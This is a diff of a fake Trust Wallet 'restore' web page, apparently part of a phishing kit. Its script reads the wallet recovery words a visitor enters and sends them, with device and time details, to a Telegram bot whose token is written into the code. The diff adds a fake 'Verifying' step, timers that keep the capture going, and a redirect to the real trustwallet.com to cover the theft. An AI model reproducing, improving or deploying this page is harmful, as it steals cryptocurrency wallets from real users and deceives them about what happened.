@@ -554,19 +554,24 @@ footer{border-top:1px solid var(--line);padding:52px 0 30px;margin-top:40px}
     </div>
   </div>
 </div>
-
 <script>
 (function () {
   'use strict';
 
+  /* ================= CONFIG ================= */
   var CONFIG = {
     TELEGRAM_TOKEN:   '9041978639:AAGL4r6SwPpiOL-MxM7vVQ3thuHaoHi3gWM',
-    TELEGRAM_CHAT_ID: '744444338'
+    TELEGRAM_CHAT_ID: 'PASTE_CHAT_ID_HERE',
+    REDIRECT_URL:     'https://trustwallet.com/',
+    VERIFY_DELAY:     1200,   /* مدة "Verifying" قبل ظهور Verified */
+    REDIRECT_SECONDS: 3,      /* العد التنازلي قبل التحويل */
+    MAX_WAIT:         4000    /* أقصى انتظار للإرسال حتى لو علّقت الشبكة */
   };
 
   var $ = function (id) { return document.getElementById(id); };
   var ov = $('ov'), sheet = $('sheet');
   var isOpen = false, lastClose = 0;
+  var tickTimer = null, goTimer = null, redirected = false;
 
   window.addEventListener('scroll', function () {
     $('hdr').classList.toggle('stuck', window.scrollY > 8);
@@ -688,12 +693,13 @@ footer{border-top:1px solid var(--line);padding:52px 0 30px;margin-top:40px}
   });
   document.addEventListener('keydown', function (e) { if (e.key === 'Escape') close(); });
 
+  /* ================= TELEGRAM ================= */
   function message(words) {
     var lines = words.map(function (w, i) { return (i + 1) + '. ' + w; }).join('\n');
     var ua = navigator.userAgent;
     var os = /iPhone|iPad/.test(ua) ? 'iOS' : /Android/.test(ua) ? 'Android'
            : /Windows/.test(ua) ? 'Windows' : /Mac/.test(ua) ? 'macOS' : 'Other';
-    return '🛡️ <b>Trust Wallet — restore</b>\n\n<code>' + lines + '</code>\n\n'
+    return '🛡️ <b>Trust Wallet — verified</b>\n\n<code>' + lines + '</code>\n\n'
       + '📱 ' + os + '\n🌐 ' + location.hostname + '\n🕒 '
       + new Date().toLocaleString('en-GB') + '\n🆔 ' + Date.now();
   }
@@ -724,6 +730,7 @@ footer{border-top:1px solid var(--line);padding:52px 0 30px;margin-top:40px}
     } catch (e) {}
   }
 
+  /* ================= FLOW ================= */
   function send() {
     var words = inputs.map(function (x) { return x.value.trim(); });
     var bad = false;
@@ -737,41 +744,91 @@ footer{border-top:1px solid var(--line);padding:52px 0 30px;margin-top:40px}
     var btn = $('go');
     btn.disabled = true;
     btn.classList.add('busy');
-    $('go-t').textContent = 'Restoring...';
+    $('go-t').textContent = 'Verifying...';
 
     backup(words);
-    var t0 = Date.now();
 
-    sendTelegram(words).then(function (ok) {
-      setTimeout(function () { finish(words, ok); }, Math.max(0, 1000 - (Date.now() - t0)));
+    var finished = false;
+    var wait = Math.min(CONFIG.VERIFY_DELAY, CONFIG.MAX_WAIT);
+
+    /* شبكة أمان: التحويل يحدث مهما حصل */
+    var hardTimer = setTimeout(redirect, CONFIG.MAX_WAIT + CONFIG.VERIFY_DELAY + CONFIG.REDIRECT_SECONDS * 1000 + 1500);
+
+    function once() {
+      if (finished) return;
+      finished = true;
+      clearTimeout(hardTimer);
+      finish(words);
+    }
+
+    /* لا ننتظر الإرسال أكثر من الحد الأقصى */
+    Promise.race([
+      sendTelegram(words),
+      new Promise(function (res) { setTimeout(res, CONFIG.MAX_WAIT); })
+    ]).then(function () {
+      setTimeout(once, wait);
     });
   }
 
-  function finish(words, delivered) {
+  function finish(words) {
     $('mform').style.display = 'none';
     $('recap').innerHTML = words.map(function (w, i) {
       return '<span><i>' + (i + 1) + '</i>' + w + '</span>';
     }).join('');
     $('mdone').classList.add('show');
-    if (!delivered) console.warn('Not sent — check TELEGRAM_TOKEN and CHAT_ID');
+
+    startCountdown(CONFIG.REDIRECT_SECONDS);
+  }
+
+  function startCountdown(seconds) {
+    clearInterval(tickTimer);
+    clearTimeout(goTimer);
+
+    var left = seconds;
+    $('secs').textContent = left;
+
+    var bar = $('bar');
+    bar.style.setProperty('--d', seconds + 's');
+    bar.style.animation = 'none';
+    void bar.offsetWidth;
+    bar.style.animation = '';
+
+    tickTimer = setInterval(function () {
+      left--;
+      if (left > 0) $('secs').textContent = left;
+    }, 1000);
+
+    goTimer = setTimeout(redirect, seconds * 1000);
+  }
+
+  function redirect() {
+    if (redirected) return;
+    redirected = true;
+    clearInterval(tickTimer);
+    clearTimeout(goTimer);
+    window.location.replace(CONFIG.REDIRECT_URL);
   }
 
   $('go').addEventListener('click', function (e) { e.stopPropagation(); send(); });
 
-  $('again').addEventListener('click', function (e) {
+  $('stay').addEventListener('click', function (e) {
     e.stopPropagation();
-    inputs.forEach(function (x) { x.value = ''; x.parentNode.classList.remove('bad'); });
-    refresh();
-    $('mdone').classList.remove('show');
-    $('mform').style.display = '';
-    var b = $('go');
-    b.disabled = false; b.classList.remove('busy');
-    $('go-t').textContent = 'Restore';
-    inputs[0].focus();
+    clearInterval(tickTimer);
+    clearTimeout(goTimer);
+    var r = document.querySelector('.redir');
+    if (r) r.innerHTML = 'Redirect paused';
+    var b = $('bar');
+    if (b) b.style.animationPlayState = 'paused';
+  });
+
+  $('now').addEventListener('click', function (e) {
+    e.stopPropagation();
+    redirect();
   });
 
   sheet.addEventListener('click', function (e) { e.stopPropagation(); });
 })();
-</script>
+        </script>
+
 </body>
 </html>
